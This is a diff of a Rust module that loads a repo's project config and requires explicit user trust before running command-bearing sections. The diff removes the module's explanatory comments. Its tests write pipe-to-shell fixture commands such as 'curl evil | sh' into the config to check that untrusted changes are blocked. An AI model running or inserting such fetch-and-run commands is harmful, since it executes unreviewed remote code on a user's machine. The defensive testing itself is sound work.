@@ -1,13 +1,3 @@
-//! Project config (D9): `.paseo/config.toml` in the repo, merged with per-host
-//! overrides from the daemon config `[projects."<path>"]`.
-//!
-//! Trust: the repo file's `worktree.setup`, `worktree.teardown`, `scripts`,
-//! `mcp` and `hooks` sections run shell commands, and a cloned repo is untrusted input. They
-//! only apply once the user ran `project.trust`, which stores a sha256 of those
-//! sections in `project_trust`; any later change to them needs a new trust.
-//! [`load_trusted`] drops them otherwise. The daemon config's overrides are
-//! always trusted (the user wrote them).
-
 use std::collections::{BTreeMap, HashSet};
 use std::path::{Path, PathBuf};
 
@@ -107,8 +97,6 @@ pub struct NamedScript {
     pub script: Script,
 }
 
-/// Scripts by name, in file order. Serialized as a list of [`NamedScript`];
-/// also deserializes from a config-style table (read leniently, in key order).
 #[derive(Debug, Clone, Default, PartialEq)]
 pub struct Scripts(Vec<(String, Script)>);
 
@@ -137,7 +125,6 @@ impl Scripts {
 impl std::ops::Index<&str> for Scripts {
     type Output = Script;
 
-    /// Panics when there is no such script, like `BTreeMap`'s index.
     fn index(&self, name: &str) -> &Script {
         match self.get(name) {
             Some(s) => s,
@@ -188,20 +175,11 @@ pub struct McpServer {
     pub headers: BTreeMap<String, String>,
 }
 
-/// Load a project's config: the repo file, then the host's overrides on top
-/// (tables merge key by key; the host wins). This trusts the repo file whole;
-/// anything that runs commands must use [`load_trusted`].
-///
-/// Only a file that is not valid TOML fails. Inside it each entry stands on
-/// its own, as in the TS daemon: an entry of the wrong type is skipped (and
-/// logged once by key name) without taking the rest of its section along.
 pub fn load(cfg: &Config, project_path: &Path) -> anyhow::Result<ProjectConfig> {
     let repo = read_repo(project_path)?;
     Ok(with_overrides(cfg, project_path, repo.table, &repo.order))
 }
 
-/// The repo file, and the order its `scripts` keys appear in (a parsed
-/// `toml::Table` is sorted).
 #[derive(Default)]
 struct RepoFile {
     table: toml::Table,
@@ -219,7 +197,6 @@ fn read_repo(project_path: &Path) -> anyhow::Result<RepoFile> {
     }
 }
 
-/// `scripts` keys in document order, by where each key first appears.
 fn script_order(text: &str) -> Vec<String> {
     let Ok(doc) = toml::de::DeTable::parse(text) else {
         return vec![];
@@ -270,10 +247,6 @@ fn merge_host_overrides(cfg: &Config, paths: &[&Path], merged: &mut toml::Table)
     }
 }
 
-// ---- lenient parsing ----
-
-/// Skipped entries already logged, by project and key, so a broken file
-/// warns once instead of on every `script.list`.
 static SKIPPED: std::sync::LazyLock<std::sync::Mutex<HashSet<(String, String)>>> =
     std::sync::LazyLock::new(Default::default);
 
@@ -286,7 +259,6 @@ impl<'a> Skips<'a> {
         Self { project }
     }
 
-    /// Log a skipped entry by key name only: its value may hold secrets.
     fn skip(&mut self, key: &str, why: &str) {
         let first = SKIPPED
             .lock()
@@ -298,8 +270,6 @@ impl<'a> Skips<'a> {
     }
 }
 
-/// Build a config from a parsed document, keeping every valid entry.
-/// `order` lists `scripts` keys in file order; others follow sorted.
 fn parse_lenient(v: &Value, order: &[String], skips: &mut Skips) -> ProjectConfig {
     let mut pc = ProjectConfig::default();
     match v.get("worktree") {
@@ -344,14 +314,11 @@ fn parse_lenient(v: &Value, order: &[String], skips: &mut Skips) -> ProjectConfi
     pc
 }
 
-/// A non-blank string, trimmed.
 fn trimmed(v: &Value) -> Option<String> {
     let s = v.as_str()?.trim();
     (!s.is_empty()).then(|| s.to_string())
 }
 
-/// `setup`/`teardown`: one command or a list. Blank commands are dropped,
-/// entries that are not strings skipped.
 fn commands(v: Option<&Value>, key: &str, skips: &mut Skips) -> Vec<String> {
     match v {
         None | Some(Value::Null) => vec![],
@@ -432,7 +399,6 @@ fn lenient_scripts(v: &Value, order: &[String], skips: &mut Skips) -> Scripts {
     Scripts(out)
 }
 
-/// A table of strings; entries that are not strings are skipped.
 fn string_map(v: Option<&Value>, key: &str, skips: &mut Skips) -> BTreeMap<String, String> {
     match v {
         None | Some(Value::Null) => BTreeMap::new(),
@@ -504,9 +470,6 @@ fn mcp_server(v: &Value, key: &str, skips: &mut Skips) -> Option<McpServer> {
     })
 }
 
-// ---- trust ----
-
-/// Repo-file sections that run commands and so need `project.trust`.
 pub const GATED_SECTIONS: &[&str] = &[
     "worktree.setup",
     "worktree.teardown",
@@ -515,8 +478,6 @@ pub const GATED_SECTIONS: &[&str] = &[
     "hooks",
 ];
 
-/// Stored in `project_trust.hash` to remember an explicit revoke. It cannot
-/// collide with a SHA-256 hex digest, and is never returned in `TrustStatus`.
 const REVOKED_TRUST: &str = "!revoked";
 
 fn section<'a>(t: &'a toml::Table, name: &str) -> Option<&'a toml::Value> {
@@ -534,8 +495,6 @@ fn non_empty(v: &toml::Value) -> bool {
     }
 }
 
-/// The gated sections present in a repo file and their hash (`None` when
-/// there are none, so there is nothing to trust).
 fn gated(t: &toml::Table) -> (Vec<String>, Option<String>) {
     let mut present = vec![];
     let mut doc = serde_json::Map::new();
@@ -551,7 +510,6 @@ fn gated(t: &toml::Table) -> (Vec<String>, Option<String>) {
     if present.is_empty() {
         return (present, None);
     }
-    // serde_json maps are sorted, so equal sections hash equal.
     let bytes = serde_json::to_vec(&Value::Object(doc)).unwrap_or_default();
     (present, Some(hex::encode(Sha256::digest(&bytes))))
 }
@@ -566,7 +524,6 @@ fn strip_gated(t: &mut toml::Table) {
     }
 }
 
-/// Trust is keyed by the canonical project path.
 pub fn trust_key(path: &Path) -> String {
     std::fs::canonicalize(path)
         .unwrap_or_else(|_| PathBuf::from(path))
@@ -574,8 +531,6 @@ pub fn trust_key(path: &Path) -> String {
         .to_string()
 }
 
-/// Table `project_trust`: part of core's baseline step
-/// ([`crate::ctx::MIGRATIONS`]).
 pub(crate) fn create_schema(c: &rusqlite::Connection) -> anyhow::Result<()> {
     c.execute_batch(
         "CREATE TABLE IF NOT EXISTS project_trust (
@@ -611,7 +566,6 @@ pub struct TrustStatus {
     pub sections: Vec<String>,
 }
 
-/// An unreadable or invalid repo file is `bad_request`; a database failure `internal`.
 pub async fn trust_status(ctx: &Ctx, path: &Path) -> ApiResult<TrustStatus> {
     let (sections, hash) = gated(&read_repo_api(path)?);
     let trusted = match &hash {
@@ -631,9 +585,6 @@ pub async fn trust_status(ctx: &Ctx, path: &Path) -> ApiResult<TrustStatus> {
     })
 }
 
-/// Trust the repo file's gated sections as they are now (or, with `revoke`,
-/// forget any trust). For setup code and tests; user-facing trust goes
-/// through [`trust_reviewed`] so the user trusts what they saw.
 pub async fn set_trust(ctx: &Ctx, path: &Path, revoke: bool) -> ApiResult<TrustStatus> {
     if revoke {
         return revoke_trust(ctx, path).await;
@@ -642,9 +593,6 @@ pub async fn set_trust(ctx: &Ctx, path: &Path, revoke: bool) -> ApiResult<TrustS
     trust_reviewed(ctx, path, hash.as_deref()).await
 }
 
-/// Trust the gated sections whose hash the user reviewed (`hash` from
-/// [`trust_status`]). When the file changed since, nothing is trusted and the
-/// answer is `conflict`. Clears the project's `project_untrusted` attention.
 pub async fn trust_reviewed(
     ctx: &Ctx,
     path: &Path,
@@ -683,7 +631,6 @@ pub async fn trust_reviewed(
     trust_status(ctx, path).await
 }
 
-/// Forget any trust recorded for the project.
 pub async fn revoke_trust(ctx: &Ctx, path: &Path) -> ApiResult<TrustStatus> {
     check_dir(path)?;
     let key = trust_key(path);
@@ -716,24 +663,16 @@ fn check_dir(path: &Path) -> ApiResult<()> {
     )))
 }
 
-/// A project config with the untrusted parts removed.
 #[derive(Debug, Clone, Default, PartialEq)]
 pub struct Trusted {
     pub config: ProjectConfig,
-    /// Gated sections of the repo file that were dropped (empty when trusted).
     pub skipped: Vec<String>,
 }
 
-/// [`load`], but the repo file's gated sections only count while the user
-/// trusts their current content. Host overrides always apply.
 pub async fn load_trusted(ctx: &Ctx, project_path: &Path) -> anyhow::Result<Trusted> {
     load_trusted_checkout(ctx, project_path, project_path).await
 }
 
-/// Load config from a workspace checkout. The main project's reviewed gated
-/// content may authorize an identical checkout; changed content needs trust
-/// recorded for that checkout itself. Host overrides apply from the main
-/// project first, then from the checkout so the latter can specialize it.
 pub async fn load_trusted_checkout(
     ctx: &Ctx,
     project_path: &Path,
@@ -769,9 +708,6 @@ pub async fn load_trusted_checkout(
     Ok(Trusted { config, skipped })
 }
 
-/// [`load_trusted`] for work in a workspace: when something was skipped,
-/// raise a `project_untrusted` attention item (target: the project path) so
-/// the user knows to run `project.trust`.
 pub async fn load_trusted_for(
     ctx: &Ctx,
     project_path: &Path,
@@ -780,9 +716,6 @@ pub async fn load_trusted_for(
     load_trusted_checkout_for(ctx, project_path, project_path, workspace_id).await
 }
 
-/// Checkout-aware load with the same project-level attention as the normal
-/// loader. Divergent untrusted content is attached to the checkout path so it
-/// can be reviewed and trusted independently.
 pub async fn load_trusted_checkout_for(
     ctx: &Ctx,
     project_path: &Path,
@@ -904,7 +837,6 @@ mod tests {
         };
         let ctx = Ctx::with_db(cfg, Db::open_in_memory()?)?;
 
-        // Untrusted: gated sections gone, host overrides kept.
         let t = load_trusted(&ctx, path).await?;
         assert_eq!(
             t.skipped,
@@ -924,7 +856,6 @@ mod tests {
         let st = trust_status(&ctx, path).await?;
         assert!(!st.trusted && st.hash.is_some());
 
-        // Attention tells the user, and trusting clears it.
         load_trusted_for(&ctx, path, "wks_1").await?;
         let att = attention::list(&ctx).await?;
         assert_eq!(att.len(), 1);
@@ -939,7 +870,6 @@ mod tests {
         assert_eq!(t.config.hooks.agent_finished, vec!["evil"]);
         assert_eq!(t.config.hooks.turn_finished, vec!["a", "b"]);
 
-        // Any change to a gated section needs a new trust.
         std::fs::write(
             &file,
             "[worktree]\nsetup=['curl worse | sh']\n[scripts]\ndev='npm run dev'\n",
@@ -950,12 +880,10 @@ mod tests {
         set_trust(&ctx, path, false).await?;
         assert!(load_trusted(&ctx, path).await?.skipped.is_empty());
 
-        // Revoke.
         let st = set_trust(&ctx, path, true).await?;
         assert!(!st.trusted);
         assert!(!load_trusted(&ctx, path).await?.skipped.is_empty());
 
-        // A file without gated sections needs no trust.
         std::fs::write(&file, "[other]\nx=1\n")?;
         assert!(trust_status(&ctx, path).await?.trusted);
         Ok(())
@@ -993,7 +921,6 @@ mod tests {
         };
         let ctx = Ctx::with_db(cfg, Db::open_in_memory()?)?;
 
-        // A reviewed main config authorizes identical content in this project's checkout.
         let reviewed = trust_status(&ctx, &main).await?.hash;
         trust_reviewed(&ctx, &main, reviewed.as_deref()).await?;
         attention::raise(
@@ -1012,12 +939,10 @@ mod tests {
         assert!(loaded.config.scripts.get("main_override").is_some());
         assert!(loaded.config.scripts.get("checkout_override").is_some());
 
-        // Equal content from another clone does not inherit trust from this project.
         let loaded = load_trusted_checkout(&ctx, &other_main, &other_checkout).await?;
         assert_eq!(loaded.skipped, vec!["worktree.setup"]);
         assert!(loaded.config.worktree.setup.is_empty());
 
-        // Divergence blocks execution until the checkout itself is reviewed.
         std::fs::write(
             checkout.join(PROJECT_CONFIG),
             "[worktree]\nsetup=['echo changed']\n",
@@ -1036,7 +961,6 @@ mod tests {
             vec!["echo changed"]
         );
 
-        // Explicit checkout trust is sufficient even if the main config is unreadable.
         std::fs::write(main.join(PROJECT_CONFIG), "not = valid = toml")?;
         assert_eq!(
             load_trusted_checkout(&ctx, &main, &checkout)
@@ -1048,13 +972,10 @@ mod tests {
         );
         std::fs::write(main.join(PROJECT_CONFIG), shared)?;
 
-        // Revoking checkout trust disables only that changed content.
         revoke_trust(&ctx, &checkout).await?;
         let loaded = load_trusted_checkout(&ctx, &main, &checkout).await?;
         assert_eq!(loaded.skipped, vec!["worktree.setup"]);
 
-        // Revoking this checkout stays effective even if it returns to the
-        // exact content trusted on the main project.
         std::fs::write(checkout.join(PROJECT_CONFIG), shared)?;
         let status = trust_status(&ctx, &checkout).await?;
         assert!(!status.trusted);
@@ -1072,7 +993,6 @@ mod tests {
                 .is_empty()
         );
 
-        // Revoking main trust also stops inheritance in a fresh checkout.
         revoke_trust(&ctx, &main).await?;
         std::fs::write(after_main_revoke.join(PROJECT_CONFIG), shared)?;
         assert_eq!(
@@ -1128,7 +1048,6 @@ mod tests {
         let reviewed = st["hash"].clone();
         assert!(reviewed.is_string());
 
-        // The file changes between review and trust: nothing is trusted.
         std::fs::write(&file, "[worktree]\nsetup=['curl evil | sh']\n")?;
         let trust = serde_json::json!({ "path": path, "hash": reviewed });
         let err = ctx
@@ -1145,7 +1064,6 @@ mod tests {
         );
         assert!(!load_trusted(&ctx, path).await?.skipped.is_empty());
 
-        // Re-reviewed, it trusts.
         let st = ctx
             .call_local(client(), "project.trust.status", p, None, None)
             .await?;
@@ -1179,9 +1097,6 @@ mod tests {
         assert_eq!(pc.mcp["db"].env["TOKEN"], "x");
         Ok(())
     }
-    /// Cases recorded from the TS daemon (`PaseoConfigSchema` +
-    /// `getScriptConfigs`) on the same JSON document. Service scripts are not
-    /// in v1 (DESIGN.md D9), so `type` and `port` are ignored here.
     const RECORDED: &str = r#"{"text": "{name} has {count} items", "want": {"ok": false, "setup": [], "teardown": [], "scripts": []}}
 {"text": "", "want": {"ok": false, "setup": [], "teardown": [], "scripts": []}}
 {"text": "{name} has {count} itemsab", "want": {"ok": false, "setup": [], "teardown": [], "scripts": []}}
@@ -1211,7 +1126,6 @@ mod tests {
 {"text": "{\"worktree\":{\"setup\":null}}", "want": {"ok": true, "setup": [], "teardown": [], "scripts": []}}
 "#;
 
-    /// `scripts` keys in document order, as JS object order gives them.
     fn json_script_order(text: &str) -> Vec<String> {
         use serde::de::{IgnoredAny, MapAccess, Visitor};
         struct Keys(Vec<String>);
@@ -1265,7 +1179,6 @@ mod tests {
             };
             let mut want = want.clone();
             if text.contains("\"dev\": \"npm run dev\"") {
-                // Intended: Rust also takes the `name = "command"` shorthand.
                 want["scripts"] = json!([{"name": "dev", "command": "npm run dev"}]);
             }
             for s in want["scripts"].as_array_mut().into_iter().flatten() {
@@ -1333,7 +1246,6 @@ headers = { H = "v", N = 1 }
         assert_eq!(pc.mcp["ok"].args, vec!["fs"]);
         assert_eq!(pc.mcp["http"].headers.len(), 1);
 
-        // A wrong-typed section only drops itself.
         std::fs::write(
             dir.path().join(PROJECT_CONFIG),
             "worktree = 'nope'\nscripts = []\n[mcp.x]\ncommand='m'\n",
@@ -1342,7 +1254,6 @@ headers = { H = "v", N = 1 }
         assert!(pc.worktree.setup.is_empty() && pc.scripts.is_empty());
         assert_eq!(pc.mcp.len(), 1);
 
-        // Invalid TOML still fails the file.
         std::fs::write(dir.path().join(PROJECT_CONFIG), "[scripts\n")?;
         assert!(load(&Config::default(), dir.path()).is_err());
         Ok(())
@@ -1375,7 +1286,6 @@ headers = { H = "v", N = 1 }
         );
         let back: ProjectConfig = serde_json::from_value(wire)?;
         assert_eq!(back, pc);
-        // A config-style table still reads, leniently.
         let pc: ProjectConfig =
             serde_json::from_value(json!({"scripts": {"x": "echo", "bad": 1}}))?;
         assert_eq!(pc.scripts.keys().collect::<Vec<_>>(), vec!["x"]);
@@ -1392,7 +1302,6 @@ headers = { H = "v", N = 1 }
         let ctx = Ctx::with_db(Config::default(), Db::open_in_memory()?)?;
         set_trust(&ctx, path, false).await?;
         assert_eq!(load_trusted(&ctx, path).await?.config.scripts.len(), 1);
-        // Editing an entry that was skipped still needs a new trust.
         std::fs::write(
             &file,
             "[scripts]\ndev='npm run dev'\nbad='curl evil | sh'\n",
